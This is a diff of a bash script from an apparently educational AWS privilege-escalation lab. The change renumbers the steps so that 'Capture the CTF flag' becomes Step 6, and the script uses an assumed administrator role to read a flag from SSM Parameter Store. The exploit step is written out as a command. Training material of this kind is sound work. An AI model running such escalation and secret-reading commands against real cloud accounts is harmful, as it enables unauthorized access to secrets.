@@ -173,14 +173,12 @@ if [[ ! $NEW_IDENTITY == *"$ADMIN_ROLE_NAME"* ]]; then
 fi
 echo -e "${GREEN}✓ Verified identity as $ADMIN_ROLE_NAME${NC}\n"
 
-# [EXPLOIT] Step 6: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 6: Escalation is proven by the CTF flag capture step${NC}"
 echo ""
 
-# [EXPLOIT] Step 7: Capture the CTF flag
+# [EXPLOIT] Step 6: Capture the CTF flag
 # The assumed role has AdministratorAccess, which grants ssm:GetParameter implicitly.
 # Use the current session credentials (assumed role) to read the scenario flag.
-echo -e "${YELLOW}Step 7: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 6: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/sts-001-to-admin"
 show_attack_cmd "Attacker (assumed role)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
